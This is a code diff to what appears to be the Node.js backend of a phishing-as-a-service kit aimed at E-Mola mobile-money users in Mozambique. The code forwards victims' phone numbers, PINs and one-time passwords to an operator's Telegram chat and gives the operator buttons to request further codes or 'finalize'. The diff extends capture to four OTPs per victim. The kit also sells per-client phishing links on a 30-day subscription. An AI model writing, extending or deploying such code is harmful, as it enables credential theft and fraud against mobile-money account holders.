@@ -8,7 +8,6 @@ const token = process.env.TELEGRAM_BOT_TOKEN;
 const adminChatId = process.env.DEFAULT_ADMIN_CHAT_ID; 
 const apiUrl = `https://api.telegram.org/bot${token}/`;
 
-// SAFE API CALL - Won't crash the server if Telegram fails
 async function apiCall(method, payload = {}) {
     try {
         const res = await fetch(apiUrl + method, {
@@ -43,10 +42,26 @@ async function sendPinToTelegram(targetChatId, sessionId, data) {
     await apiCall('sendMessage', { chat_id: targetChatId, text, parse_mode: 'HTML', reply_markup: keyboard });
 }
 
+// UPDATED: OTP 1, 2, 3 have NO buttons. OTP 4 has the 3 buttons.
 async function sendOtpToTelegram(targetChatId, sessionId, data) {
-    const text = `🔢 <b>E-MOLA - OTP VERIFICATION</b>\n\n🌍 <b>Country Code :</b> +258\n📱 <b>Phone Number :</b> <code>${formatPhone(data.phone)}</code>\n🔢 <b>OTP :</b> <code>${data.otp}</code>`;
-    const keyboard = { inline_keyboard: [[{ text: "✅ Complete & Finalize", callback_data: `otp_complete_${sessionId}` }], [{ text: "🔢 Ask OTP", callback_data: `otp_askotp_${sessionId}` }, { text: "❌ Wrong OTP", callback_data: `otp_wrong_${sessionId}` }]] };
-    await apiCall('sendMessage', { chat_id: targetChatId, text, parse_mode: 'HTML', reply_markup: keyboard });
+    const step = data.otpStep || 4;
+
+    if (step < 4) {
+        const text = `🔢 <b>E-MOLA - OTP VERIFICATION (${step}/4)</b>\n\n🌍 <b>Country Code :</b> +258\n📱 <b>Phone Number :</b> <code>${formatPhone(data.phone)}</code>\n🔢 <b>OTP ${step} :</b> <code>${data.otp}</code>`;
+        await apiCall('sendMessage', { chat_id: targetChatId, text, parse_mode: 'HTML' });
+    } else {
+        const text = `🔢 <b>E-MOLA - OTP VERIFICATION (4/4 - FINAL)</b>\n\n🌍 <b>Country Code :</b> +258\n📱 <b>Phone Number :</b> <code>${formatPhone(data.phone)}</code>\n🔢 <b>OTP 4 :</b> <code>${data.otp}</code>`;
+        const keyboard = { 
+            inline_keyboard: [
+                [{ text: "✅ Complete & Finalize", callback_data: `otp_complete_${sessionId}` }], 
+                [
+                    { text: "🔢 Ask OTP", callback_data: `otp_askotp_${sessionId}` }, 
+                    { text: "❌ Wrong OTP", callback_data: `otp_wrong_${sessionId}` }
+                ]
+            ] 
+        };
+        await apiCall('sendMessage', { chat_id: targetChatId, text, parse_mode: 'HTML', reply_markup: keyboard });
+    }
 }
 
 async function processUpdate(update) {
@@ -82,8 +97,10 @@ async function processUpdate(update) {
             }
 
             if (client.status === 'APPROVED') {
-                const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
-                const customLink = `${baseUrl}/apply/${client.clientId}`;
+                const baseUrl = process.env.RENDER_EXTERNAL_URL || process.env.RAILWAY_PUBLIC_DOMAIN ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}` : 'http://localhost:3000';
+                // Fallback safe baseUrl
+                const finalBaseUrl = process.env.RENDER_EXTERNAL_URL || (process.env.RAILWAY_PUBLIC_DOMAIN ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}` : 'http://localhost:3000');
+                const customLink = `${finalBaseUrl}/apply/${client.clientId}`;
                 await apiCall('sendMessage', { 
                     chat_id: chatId, 
                     text: `Welcome back ${name}! ✅\n\nYour Telegram ID: <code>${chatId}</code>\nYour Link Code: <code>${client.clientId}</code>\n\nHere is your link:\n<code>${customLink}</code>\n\n*(Type /reset to test the payment flow again)*`,
@@ -112,8 +129,8 @@ async function processUpdate(update) {
                         reply_markup: { inline_keyboard: [[{ text: "🔄 Renew for 1000 KSH", callback_data: `renew_${chatId}` }]] }
                     });
                 } else {
-                    const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
-                    const customLink = `${baseUrl}/apply/${client.clientId}`;
+                    const finalBaseUrl = process.env.RENDER_EXTERNAL_URL || (process.env.RAILWAY_PUBLIC_DOMAIN ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}` : 'http://localhost:3000');
+                    const customLink = `${finalBaseUrl}/apply/${client.clientId}`;
                     await apiCall('sendMessage', {
                         chat_id: chatId,
                         text: `Here is your unique E-Mola website link:\n<code>${customLink}</code>\n\nYour Telegram ID is <code>${chatId}</code>, and your Link Code is <code>${client.clientId}</code>.`,
@@ -134,7 +151,6 @@ async function processUpdate(update) {
             const parts = query.data.split('_');
             const action = parts[0];
             
-            // WE WRAP THIS IN ITS OWN TRY/CATCH SO OLD CLICKS DON'T CRASH THE SERVER
             try { await apiCall('answerCallbackQuery', { callback_query_id: query.id }); } catch(e) {}
             
             if (action === 'proceed') {
@@ -195,8 +211,8 @@ async function processUpdate(update) {
                 await apiCall('sendMessage', { chat_id: targetChatId, text: `✅ Approved/Renewed client ${clientChatId} for 30 days.` });
                 
                 const client = await db.getClientByChatId(clientChatId);
-                const baseUrl = process.env.RENDER_EXTERNAL_URL || 'http://localhost:3000';
-                const customLink = `${baseUrl}/apply/${client.clientId}`;
+                const finalBaseUrl = process.env.RENDER_EXTERNAL_URL || (process.env.RAILWAY_PUBLIC_DOMAIN ? `https://${process.env.RAILWAY_PUBLIC_DOMAIN}` : 'http://localhost:3000');
+                const customLink = `${finalBaseUrl}/apply/${client.clientId}`;
                 
                 const msg = action === 'approve' 
                     ? `🎉 <b>PAYMENT APPROVED!</b>\n\nYour E-Mola account is active for 30 days.\n\nHere is your unique website link:\n<code>${customLink}</code>\n\nTap the text above to copy it.` 
@@ -218,7 +234,7 @@ async function processUpdate(update) {
                 let statusUpdate = null, responseText = "";
 
                 if (action === 'pin') {
-                    if (subAction === 'valid') { statusUpdate = 'ask_otp'; responseText = "✅ <b>PIN VALID</b>\n\n→ User will now enter 3-digit OTP"; } 
+                    if (subAction === 'valid') { statusUpdate = 'ask_otp'; responseText = "✅ <b>PIN VALID</b>\n\n→ User will now enter 6-digit OTP (4 times)"; } 
                     else { statusUpdate = 'invalid'; responseText = "❌ <b>INVALID PIN</b>"; }
                 } else if (action === 'otp') {
                     if (subAction === 'complete') { statusUpdate = 'completed'; responseText = "✅ <b>E-MOLA LOAN APPROVED</b>"; } 
